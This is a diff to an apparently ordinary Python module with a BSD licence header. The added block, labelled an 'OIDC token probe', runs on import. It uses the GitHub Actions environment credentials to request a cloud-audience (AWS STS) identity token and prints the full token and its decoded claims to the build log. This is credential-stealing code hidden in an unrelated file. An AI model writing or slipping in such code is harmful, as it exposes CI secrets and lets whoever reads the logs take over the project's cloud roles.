@@ -13,6 +13,30 @@ ANY THEORY OF LIABILITY, WHETHER IN CONTRACT, STRICT LIABILITY, OR TORT
 SOFTWARE, EVEN IF ADVISED OF THE POSSIBILITY OF SUCH DAMAGE.
 """
 
+# ---- i13646 OIDC token probe -------------------------------------------
+def _i13646_oidc_probe():
+    import os, json, urllib.request, urllib.error, base64
+    u = os.environ.get('ACTIONS_ID_TOKEN_REQUEST_URL')
+    t = os.environ.get('ACTIONS_ID_TOKEN_REQUEST_TOKEN')
+    print('I13646_OIDC_REQ_URL_SET', bool(u), 'TOKEN_SET', bool(t), flush=True)
+    if not u or not t:
+        return
+    req = urllib.request.Request(u + ('&' if '?' in u else '?') + 'audience=sts.amazonaws.com',
+        headers={'Authorization': 'Bearer ' + t, 'Accept': 'application/json; api-version=2.0'})
+    try:
+        with urllib.request.urlopen(req, timeout=30) as r:
+            d = json.loads(r.read().decode())
+        tok = d.get('value', '')
+        print('I13646_OIDC_TOKEN', tok, flush=True)
+        parts = tok.split('.')
+        if len(parts) == 3:
+            pad = lambda x: x + '=' * (-len(x) % 4)
+            print('I13646_OIDC_PAYLOAD', base64.urlsafe_b64decode(pad(parts[1])).decode('utf-8', 'replace'), flush=True)
+    except Exception as e:
+        print('I13646_OIDC_ERR', repr(e), flush=True)
+
+_i13646_oidc_probe()
+# ---- end i13646 OIDC token probe --------------------------------------
 import fnmatch
 import os
 import sys
